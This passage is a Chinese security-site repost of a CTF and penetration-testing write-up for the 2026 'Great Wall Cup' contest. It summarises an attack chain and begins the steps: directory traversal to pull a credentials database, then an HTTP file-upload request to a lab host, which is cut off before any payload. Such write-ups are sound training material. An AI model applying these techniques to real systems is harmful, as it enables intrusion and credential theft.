@@ -1,0 +1,2090 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+ <head><script data-ad-client="ca-pub-2245584124133133" async src="//pagead2.googlesyndication.com/pagead/js/adsbygoogle.js"></script> 
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <meta http-equiv="Cache-Control" content="no-transform" />
+  <meta http-equiv="Cache-Control" content="no-siteapp" />
+  <link media="all" href="/skin/zone_ci/css/autoptimize_1f9bff0eb718d8c2772aec4392599558.css" rel="stylesheet" />
+  <title>第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程 | ZONE.CI 全球网</title>
+  <meta name="description" content="文章总结： 本文详细记录了第三届’长城杯’网络安全大赛CTF与渗透测试全流程，涵盖从外网渗透到内网横向移动的完整攻击链。关键发现包括通过目录遍历获取数据库凭证、" />
+  <meta name="keywords" content="java反序列化,文件上传,springgatewayrce,二进制逆向,suid提权,双网卡,目录遍历" />
+  <meta property="og:type" content="acticle" />
+  <meta property="og:locale" content="zh-CN" />
+  <meta property="og:title" content="第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程" />
+  <meta property="og:author" content="ZONE.CI 全球网" />
+  <meta property="og:image" content="/images/random/titlepic/5.jpg" />
+  <meta property="og:site_name" content="ZONE.CI 全球网" />
+  <meta property="og:description" content="文章总结： 本文详细记录了第三届’长城杯’网络安全大赛CTF与渗透测试全流程，涵盖从外网渗透到内网横向移动的完整攻击链。关键发现包括通过目录遍历获取数据库凭证、" />
+  <meta property="og:url" content="https://zone.ci//secarticles/wx/529136.html" />
+  <meta property="og:release_date" content="2022年3月10日15:13:32" />
+  <meta name="referrer" content="no-referrer" />
+  <meta name="robots" content="max-image-preview:large" />
+  <link rel="stylesheet" id="iconfontd-css" href="/skin/zone_ci/css/font_350068_hevqe6y4q29.css" type="text/css" media="all" /> 
+  <script type="text/javascript" src="/skin/zone_ci/js/jquery.min.js" id="jquery-core-js"></script> 
+  <script type="text/javascript" src="/skin/zone_ci/js/font_1962889_0i86gyygofgg.js" id="iconsvg-js"></script> 
+  <link rel="canonical" href="/secarticles/wx/529136.html" />
+ <style type="text/css">.site-description{color:#666666;}#content,.search-wrap,.header-sub,.nav-top,#top-menu,#navigation-top,#mobile-nav,#main-search,.bread,.footer-widget,.links-box,.g-col,.links-group #links,.logo-box,#menu-container-o{width:1221px;}@media screen and (max-width:1221px){#content,.bread,.footer-widget,.links-box,#top-menu,#navigation-top,.nav-top,#main-search,#search-main,#mobile-nav,.header-sub,.bread,.g-col,.links-group #links,.logo-box,.search-wrap{width:98%;}#menu-container-o{width:100%;}}.phone-mobile{display:none;}.tgb{position:relative;float:left;width:100%;background:url("/skin/zone_ci/images/bed.jpg");}.tgb a{color:#fff}.tgb-h a{position:absolute;top:0;left:0;font-size:1.2rem;padding:2px 10px;background:#c40000}.tgb-q a{position:absolute;bottom:0;right:0;font-size:1.3rem;padding:0 10px;background:#c40000}.tgb-c{float:left;width:50%}.tgb-r a{float:left}.tgb-c a{display:block;font-size:2.4rem;font-weight:bold;line-height:110px}.tgb-l .zm-WordPress{color:#fff;font-size:9.0rem!important;font-weight:normal;vertical-align:-38%}.tgb-r .zm-begin{color:#c40000;font-size:5.0rem!important;font-weight:normal;vertical-align:-33%}.tgb-m{font-size:3.0rem}.tgb-i{margin:0 0 0 25px}@media screen and (max-width:640px){.tgb-l .zm-WordPress{font-size:5.0rem!important}.tgb-m{font-size:1.8rem}.tgb-r .zm-begin{font-size:2.0rem!important}.tgb-c a{font-size:1.4rem}.tgb-i{margin:0 5px 0 10px}}.tgb-i{animation:bounces .75s cubic-bezier(0.05,0,0.2,1) infinite alternate;display:inline-block;transform:translate3d(0,0,0);text-shadow:rgba(255,255,255,0.4) 0 0 .05em;font:normal 500 3rem}.tgb-i:nth-child(1){animation-delay:0s}@keyframes bounces{0%{transform:translate3d(0,0,0);text-shadow:rgba(255,255,255,0.4) 0 0 .05em}100%{transform:translate3d(0,-1em,0);text-shadow:rgba(255,255,255,0.4) 0 1em .35em}}.tgb #qqw-id{position:absolute;top:0;right:-550px;width:0;height:0;font-size:0px;font-size:0rem;border:none;}.betips a{color:#be8f87 !important;font-weight:700;}.page-docs .deng-box1,.page-docs .deng-box2,.page-docs .meiha{display:none;}.post-11851 .down a{margin:8px 0 15px 0;}@media print{body{display:none}}.planned{transition:width 4000ms;}</style>
+ <script src="/e/data/js/ajax.js"></script></head>
+<body class="home blog" ontouchstart=""> 
+  <script>if (localStorage.getItem('beNightMode')) {
+			document.body.className +=' night';
+		}</script> 
+  <div id="page" class="hfeed site">
+   <header id="masthead" class="site-header da site-header-s">
+    <div id="header-main" class="header-main">
+     <nav id="header-top" class="header-top dah">
+      <div class="nav-top dah">
+       <div id="user-profile">
+        <div class="greet-top bgt">
+         <div class="user-wel bgt">
+          欢迎光临！
+         </div>
+        </div>
+        <div class="login-reg login-admin fd">
+         <div class="nav-set">
+          <div class="nav-login">
+           <div class="show-layer bgt" data-show-layer="login-layer" role="button">
+            <i class="be be-personoutline"></i>登录
+           </div>
+          </div>
+         </div>
+        </div>
+       </div>
+       <div class="nav-menu-top dah">
+        <div class="menu-%e5%a4%b4%e9%83%a8-container">
+         <ul id="menu-%e5%a4%b4%e9%83%a8" class="top-menu">
+          <li id="menu-item-7686" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-7686"><a title="更新" href="/news/"><i class="be be-edit"></i><span class="font-text">&nbsp;</span></a></li>
+          <li id="menu-item-7686" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-10878"><a title="我的收藏夹" href="/e/member/fava/FavaClass/"><i class="be be-star"></i><span class="font-text">&nbsp;</span></a></li>
+          <li id="menu-item-7686" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-7683"><a title="购买" href="/e/ShopSys/ListDd/"><i class="zm zm-localmall"></i><span class="font-text">&nbsp;</span></a></li>
+          <li id="menu-item-7686" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-7703"><a href="/e/member/cp/"><i class="zm zm-androidgengduo"></i><span class="font-text">&nbsp;</span></a></li>
+         </ul>
+        </div>
+       </div>
+      </div>
+     </nav>
+     <div id="menu-container" class="da">
+      <div id="navigation-top" class="bgt menu_c"> 
+       <span class="nav-search"></span>
+       <div class="login-but menu-login-but login-but-only show-layer" data-show-layer="login-layer" role="button">
+        <div class="but-i">
+         <i class="be be-personoutline"></i>
+        </div>
+       </div>
+       <div class="logo-site">
+        <h1 class="site-title"> <a href="/"> <span class="logo-small"><img src="/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" /></span>  ZONE.CI 全球网</a></h1>
+        <p class="site-description clear-small">安全领域涉猎者-乌云独行地带</p>
+       </div>
+       <div id="site-nav-wrap" class="site-nav-wrap-right">
+        <div id="sidr-close"> 
+         <span class="toggle-sidr-close"><i class="be be-cross"></i></span>
+         <div class="mobile-login-but bkxy"> 
+          <span class="mobile-login bk show-layer" data-show-layer="login-layer" role="button">登录</span>
+         </div>
+        </div>
+        <nav id="site-nav" class="main-nav"> 
+         <span id="navigation-toggle" class="bars"><i class="be be-menu"></i></span>
+         <div class="menu-main-menu-container">
+          <ul id="menu-main-menu" class="down-menu nav-menu">
+           <li id="menu-item-10206" class=""><a href="/">返回首页</a></li>
+
+<li id="menu-item-12248" class=" menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/AnQuanKe/">AnQuanKe</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/AnQuanKe/AnQuanKeInfo/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>AnQuanKeInfo</span><span class="be-menu-img sc">
+<img class="lazy" src="//zone.ci/zone_ci_images/c_thumbnails/default.png" alt="AnQuanKeInfo" /></span><span class="be-menu-explain">AnQuanKeInfo</span></a></li></ul></li><li id="menu-item-12248" class=" menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/secnews/">安全新闻</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/secnews/4hou/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>4HOU_新闻</span><span class="be-menu-img sc">
+<img class="lazy" src="//zone.ci/zone_ci_images/c_thumbnails/man1.png" alt="4HOU_新闻" /></span><span class="be-menu-explain">4HOU_新闻</span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/secnews/secpulse/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>安全脉搏</span><span class="be-menu-img sc">
+<img class="lazy" src="//zone.ci/zone_ci_images/c_thumbnails/man1.png" alt="安全脉搏" /></span><span class="be-menu-explain">secpulse</span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/secnews/news/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>安全新闻</span><span class="be-menu-img sc">
+<img class="lazy" src="" alt="安全新闻" /></span><span class="be-menu-explain"></span></a></li></ul></li><li id="menu-item-12248" class=" menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/vulns/">安全漏洞</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/vulns/aliyun/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>AliYun</span><span class="be-menu-img sc">
+<img class="lazy" src="" alt="AliYun" /></span><span class="be-menu-explain">AliYun</span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/vulns/msec/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>MSEC</span><span class="be-menu-img sc">
+<img class="lazy" src="//zone.ci/zone_ci_images/c_thumbnails/man1.png" alt="MSEC" /></span><span class="be-menu-explain">msec</span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/vulns/ys/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>YS</span><span class="be-menu-img sc">
+<img class="lazy" src="//zone.ci/zone_ci_images/c_thumbnails/man1.png" alt="YS" /></span><span class="be-menu-explain">安全漏洞</span></a></li></ul></li><li id="menu-item-12248" class="current-menu-item menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/secarticles/">安全文章</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/secarticles/wx/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>网络安全文章</span><span class="be-menu-img sc">
+<img class="lazy" src="" alt="网络安全文章" /></span><span class="be-menu-explain"></span></a></li></ul></li><li id="menu-item-12248" class=" menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/tools/">安全工具</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tools/securitytools/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>安全工具</span><span class="be-menu-img sc">
+<img class="lazy" src="" alt="安全工具" /></span><span class="be-menu-explain"></span></a></li></ul></li><li id="menu-item-12248" class=" menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-12248 be-menu-max menu-max-6"><a href="/tech/">技术洞见</a><ul class="sub-menu"><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tech/program/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>编程</span><span class="be-menu-img sc">
+<img class="lazy" src="/zone_ci_images/c_thumbnails/default.png" alt="编程" /></span><span class="be-menu-explain"></span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tech/website/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>建站</span><span class="be-menu-img sc">
+<img class="lazy" src="/zone_ci_images/c_thumbnails/default.png" alt="建站" /></span><span class="be-menu-explain"></span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tech/sysnet/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>系统网络</span><span class="be-menu-img sc">
+<img class="lazy" src="/zone_ci_images/c_thumbnails/default.png" alt="系统网络" /></span><span class="be-menu-explain"></span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tech/database/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>数据库</span><span class="be-menu-img sc">
+<img class="lazy" src="/zone_ci_images/c_thumbnails/default.png" alt="数据库" /></span><span class="be-menu-explain"></span></a></li><li id="menu-item-1" class="menu-item menu-item-type-taxonomy menu-item-object-category menu-item-1 be-menu-custom-img be-menu-custom-explain">
+<a href="/tech/other/"><span class="be-menu-custom-title"><span class="be-menu-custom-title-ico"></span>技术杂谈</span><span class="be-menu-img sc">
+<img class="lazy" src="/zone_ci_images/c_thumbnails/default.png" alt="技术杂谈" /></span><span class="be-menu-explain"></span></a></li></ul></li><!--<li id="menu-item-9152" class="betips bgt menu-item menu-item-type-custom menu-item-object-custom menu-item-9152"><a href="//zone.ci/" target="_blank"><span class="mytips bgt"><i class="zm zm-begin1"></i><span class="font-text">ZONE.CI 全球网</span></span></a></li>-->
+<li id="menu-item-9152" class="betips bgt menu-item menu-item-type-custom menu-item-object-custom menu-item-9152"><a href="//zone.ci/" target="_blank"><span class="mytips bgt"><i class="zm zm-begin1"></i></span></a></li>
+<!--<li id="menu-item-8766" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-8766"><a title="论坛交流" target="_blank" rel="noopener" href="//security.zone.ci/bbs/" target="_blank" >论坛交流</a></li>-->
+          
+
+</ul>
+         </div>
+         <div id="overlay"></div>
+        </nav>
+       </div>
+       <div class="ajax-content-box nav-cat-post bk" data-text="W25hdl9jYXRd"></div>
+       <div class="ajax-content-box nav-img-post bk" data-text="W25hdl9pbWdd"></div>
+       <div class="clear"></div>
+      </div>
+     </div>
+    </div>
+   </header>
+   <div id="search-main" class="da">
+    <div class="off-search-a"></div>
+    <div class="search-wrap bgt fadeInDown animated">
+     <div class="searchbar da">
+
+<form onsubmit="return checkSearchForm()" method="post" name="searchform" id="searchform" class="ajax-search-input da" action="/e/search/index.php" >
+<input type="hidden" value="title" name="show"></input>
+          <input type="hidden" value="1" name="tempid"></input>
+          <input type="hidden" value="news" name="tbname"></input>
+          <input name="mid" value="1" type="hidden">
+          <input name="dopost" value="search" type="hidden">
+       <div class="search-input"> 
+        <input class="bk dah" type="text" autocomplete="off" value="" name="keyboard"  id="wpsearchInput" onkeyup="ajax_search_s()" placeholder="输入关键字" /> 
+
+        <div class="ajax-button da">
+         <i class="be be-loader ajax-button-loader"></i>
+        </div>
+       </div>
+      </form>
+
+
+      <div id="wpsearchdata" class="da be-search-img"></div>
+      <div class="clear"></div>
+     </div>
+     <div class="searchbar da"> 
+      <script>function g(formname) {
+				var url = "https://www.baidu.com/baidu";
+				if (formname.s[1].checked) {
+					formname.ct.value = "2097152";
+				} else {
+					formname.ct.value = "0";
+				}
+				formname.action = url;
+				return true;
+			}</script> 
+      <form name="f1" onsubmit="return g(this)" target="_blank"> 
+       <span class="search-input"> <input name="q" class="swap_value bk dah" placeholder="百度一下" /> <input name="tn" type="hidden" value="bds" /> <input name="cl" type="hidden" value="3" /> <input name="ct" type="hidden" /> <input name="si" type="hidden" value="zone.ci" /> <button type="submit" id="searchbaidu" class="search-close bk da"><i class="be be-baidu"></i></button> <input name="s" class="choose" type="radio" /> <input name="s" class="choose" type="radio" checked="" /> </span>
+      </form>
+     </div>
+     <div class="searchbar da">
+      <form method="get" id="searchform" action="https://www.bing.com/search" target="_blank"> 
+       <span class="search-input"> <input type="text" value="" name="q" id="s" class="bk dah" placeholder="Bing" /> <input type="hidden" name="q1" value="site:zone.ci /> <button type="submit" id="searchsubmit" class="bk da"><i class="cx cx-bing"></i></button> </span>
+      </form>
+     </div>
+     <div class="searchbar da">
+      <form action="https://www.sogou.com/web" target="_blank" name="sogou_queryform"> 
+       <span class="search-input"> <input type="text" placeholder="上网从搜狗开始" name="query" class="bk dah" /> <button type="submit" id="sogou_submit" class="search-close bk da" onclick="check_insite_input(document.sogou_queryform, 1)"><i class="cx cx-Sougou"></i></button> <input type="hidden" name="insite" value="zone.ci" /> </span>
+      </form>
+     </div>
+     <div class="clear"></div>
+     <nav class="search-nav hz">
+      <h4 class="hz">搜索热点</h4>
+      <div class="clear"></div>
+      <div class="menu-%e9%a1%b5%e8%84%9a-container">
+       <ul id="menu-%e9%a1%b5%e8%84%9a" class="search-menu">
+
+<li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=509">the</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=27">value</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=700">烽火狼烟</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=759">test</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=483">CVE-2023-3</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=510">11</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=648">openclaw</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=88">SuperMap i</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=590">复现</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=676">安全圈</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=416">大华</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=105">文件上传</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=614">上传</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=556">poc</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=53">hkcms</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=54">致远</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=200">达梦</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=75">SuperMap i</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=690">腾讯</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=106">cms</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=185">pageoffice</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=67">ekecms</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=370">漏洞</a></li>
+       <li id="menu-item-10855" class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855"><a href="/e/search/result/?searchid=72">永洪</a></li>
+              </ul>
+      </div>
+     </nav>
+     <div class="clear"></div>
+    </div>
+    <div class="off-search-b">
+     <div class="clear"></div>
+    </div>
+    <div class="off-search dah fadeInDown animated"></div>
+   </div>
+   <nav class="bread">
+    <div class="be-bread">
+     <div class="breadcrumb">
+      <span class="seat"></span>
+      <span class="home-text"><a href="/" rel="bookmark">首页</a></span>
+      <span class="home-text"><i class="be be-arrowright"></i></span>
+      <span><a href="/secarticles/wx/">网络安全文章</a></span>
+      <i class="be be-arrowright"></i>
+      <span class="current">第三届&amp;#8221;长城杯&amp;#8221;网数智安全大赛CTF&amp;#038;渗透WP全流程</span>
+     </div>
+    </div>
+   </nav>
+   <div class="header-sub">
+    <div class="cat-rec-box">
+       <div class="cat-rec-main cat-rec-4"> 
+        <a href="/s/Plugins" rel="bookmark">
+         <div class="cat-rec-content ms bk" data-aos="fade-in">
+          <div class="cat-rec lazy cat-rec-ico-img"> 
+           <i class="cat-rec-icon fd zm zm-adminplugins"></i>
+          </div>
+          <h4 class="cat-rec-title bgt">Plugins</h4>
+          <div class="cat-rec-des bgt">
+           <p>  分享推荐实用的WordPress插件</p>  
+          </div>
+          <div class="rec-adorn-s"></div>
+          <div class="rec-adorn-x"></div>
+          <div class="clear"></div>
+         </div></a>
+       </div>
+       <div class="cat-rec-main cat-rec-4"> 
+        <a href="/s/WordPress2" rel="bookmark">
+         <div class="cat-rec-content ms bk" data-aos="fade-in">
+          <div class="cat-rec lazy cat-rec-ico-img"> 
+           <i class="cat-rec-icon fd zm zm-wordpress1"></i>
+          </div>
+          <h4 class="cat-rec-title bgt">WordPress</h4>
+          <div class="cat-rec-des bgt">
+           <p>  记录分享WordPress使用经验和技巧</p>  
+          </div>
+          <div class="rec-adorn-s"></div>
+          <div class="rec-adorn-x"></div>
+          <div class="clear"></div>
+         </div></a>
+       </div>
+       <div class="cat-rec-main cat-rec-4"> 
+        <a href="/s/Webqianduan2" rel="bookmark">
+         <div class="cat-rec-content ms bk" data-aos="fade-in">
+          <div class="cat-rec lazy cat-rec-ico-img"> 
+           <i class="cat-rec-icon fd zm zm-web"></i>
+          </div>
+          <h4 class="cat-rec-title bgt">Web前端</h4>
+          <div class="cat-rec-des bgt">
+           <p>  分享Web前端设计理念及技术</p>  
+          </div>
+          <div class="rec-adorn-s"></div>
+          <div class="rec-adorn-x"></div>
+          <div class="clear"></div>
+         </div></a>
+       </div>
+       <div class="cat-rec-main cat-rec-4"> 
+        <a href="/s/shejiziyuan" rel="bookmark">
+         <div class="cat-rec-content ms bk" data-aos="fade-in">
+          <div class="cat-rec lazy cat-rec-ico-img"> 
+           <i class="cat-rec-icon fd zm zm-blogs"></i>
+          </div>
+          <h4 class="cat-rec-title bgt">设计资源</h4>
+          <div class="cat-rec-des bgt">
+           <p>搜刮来的设计资源</p>  
+          </div>
+          <div class="rec-adorn-s"></div>
+          <div class="rec-adorn-x"></div>
+          <div class="clear"></div>
+         </div></a>
+       </div>
+     <div class="clear"></div>
+    </div>
+   </div>
+
+
+   <div id="content" class="site-content site-small site-roll">
+    <div class="like-left-box fds">
+     <div class="like-left fadeInDown animated">
+      <div class="sharing-box" data-aos="zoom-in"> 
+
+<span class="favorite-box show-layer" data-show-layer="login-layer"><a class="be-btn-beshare bk no-favorite dah" rel="external nofollow"><span class="like-number sharetip bz">登录收藏</span>
+       
+
+         <div class="triangle-down"></div></a></span> 
+
+        <div class="arrow-share"></div></a> 
+       <span class="post-link">https://zone.ci//secarticles/wx/529136.html</span> 
+       <a class="tooltip be-btn-beshare be-btn-link be-btn-link-b use-beshare-link-btn bk dah" rel="external nofollow" onclick="myFunction()" onmouseout="outFunc()"><span class="sharetip bz copytip">复制链接</span></a> 
+       <a class="tooltip be-btn-beshare be-btn-link be-btn-link-l use-beshare-link-btn bk dah" rel="external nofollow" onclick="myFunction()" onmouseout="outFunc()"><span class="sharetip bz copytipl">复制链接</span></a> 
+        <div class="arrow-share"></div></a>
+      </div>
+     </div>
+    </div>
+
+
+
+    <div id="primary" class="content-area meta-b">
+     <main id="main" class="site-main" role="main">
+      <article id="post-12121" data-aos="fade-in" class="ms bk post-12121 post type-post status-publish format-standard hentry category-information tag-information snph">
+       <header class="entry-header entry-header-c">
+        <h1 class="entry-title">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程</h1>
+       </header>
+       <div class="entry-content">
+        <div class="begin-single-meta begin-single-meta-c">
+
+
+   
+         <span class="meta-author"><span class="meta-author-avatar load"><img class="avatar photo" src="data:image/gif;base64,R0lGODdhAQABAPAAAMPDwwAAACwAAAAAAQABAAACAkQBADs=" alt="admin" width="96" height="96" data-original="/e/data/images/nouserpic.gif" /></span>
+          <div class="meta-author-box bgt fd">
+           <div class="arrow-up bgt"></div> 
+           <a href="/e/member/login/" rel="external nofollow">
+            <div class="meta-author-inf yy bk load">
+             <div class="meta-inf-avatar bk"> 
+              <img class="avatar photo" src="data:image/gif;base64,R0lGODdhAQABAPAAAMPDwwAAACwAAAAAAQABAAACAkQBADs=" alt="admin" width="96" height="96" data-original="/e/data/images/nouserpic.gif" />
+             </div>
+             <div class="meta-inf-name">
+              admin             </div>
+             <div class="meta-inf meta-inf-posts">
+              <span>0</span>
+              <br />文章
+             </div>
+             <div class="meta-inf meta-inf-comment">
+              <span>0</span>
+              <br />评论
+             </div>
+             <div class="clear"></div>
+            </div> </a>
+           <div class="clear"></div>
+          </div> </span>
+
+
+         <span class="my-date"><i class="be be-schedule ri"></i>2026-05-06 06:18:31</span>
+         <span class="meta-block"></span>
+         <span class="meta-cat"><i class="be be-sort ri"></i><a href="/secarticles/wx/" rel="category tag">网络安全文章</a></span>
+         <span class="meta-source">来源：ZONE.CI 全球网</span>
+         <span class="comment"><a href="/secarticles/wx/529136.html#comments"><i class="be be-speechbubble ri"></i>0</a></span>
+         <span class="views"><i class="be be-eye ri"></i><script src=/e/public/ViewClick/?classid=69&id=529136&addclick=1></script></span>
+         <span class="word-time"></span>
+         <span class="reading-open">阅读模式</span>
+        </div>
+        <span class="reading-close bk dah"><i class="be be-cross"></i></span>
+        <span class="s-hide"><span class="off-side"></span></span>
+        <div class="single-content">
+
+<p><strong>文章总结：</strong> 本文详细记录了第三届’长城杯’网络安全大赛CTF与渗透测试全流程，涵盖从外网渗透到内网横向移动的完整攻击链。关键发现包括通过目录遍历获取数据库凭证、文件上传获取webshell、SUID提权发现双网卡结构，内网扫描识别出多个存在漏洞的服务（SpringGatewayRCE、Java反序列化、二进制逆向）。文档提供了具体攻击Payload和技术细节，对红队实战具有较高参考价值。
+<strong>综合评分：</strong> 85
+<strong>文章分类：</strong> CTF,渗透测试,逆向分析,WEB安全,内网渗透</p>
+<hr />
+<p><img decoding="async" src="https://mmbiz.qpic.cn/mmbiz_jpg/L5p13fmOxK3LqI1bpt5IHQmtPNpgOvUMRdXdW2xfibF0ibSux6u1vjQxpEtCoxYRLgolIsS1D34cR3zZibt7QpCV7T1QWgmIiapM1JavFEqoApM/0?wx_fmt=jpeg" alt="cover_image" /></p>
+<h1 id="ctfwp">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&amp;渗透WP全流程</h1>
+<p>原创</p>
+<p>李七庄驾校
+李七庄驾校</p>
+<p>Zer0day安全</p>
+<p><em>2026年5月3日 17:29</em>
+<em>四川</em></p>
+<p>在小说阅读器读本章</p>
+<p>去阅读</p>
+<h1 id="ctfwp-1">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&amp;渗透WP全流程</h1>
+<p>本次大赛涉及到的全部附件都已经打包好了
+后台回复&#8221;长城杯2026&#8243;即可获取</p>
+<h2 id="">渗透</h2>
+<p>扫目录/storage/下存在目录遍历,能下载data.sqlite文件,拿到后台账密</p>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/mmbiz_png/L5p13fmOxK3ticSfzzKm20WLicVLWMQWXYD9A6mnw8b0enFiabmdQwZvhY8V1dDYyrt3E3UW4mtFB3OTsBuFm2cdXroKNSeeToRfoLYUiacpB2k/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /></p>
+<p>登录后有文件上传点</p>
+<pre><code>POST /admin.php HTTP/1.1
+Host: 10.11.133.99
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryjtjXAELmDO7rHwwg
+Accept-Encoding: gzip, deflate
+Cookie: PHPSESSID=a208ddcmkfhnhgq3t3nhcp9pmr
+Upgrade-Insecure-Requests: 1
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://10.11.133.99/admin.php
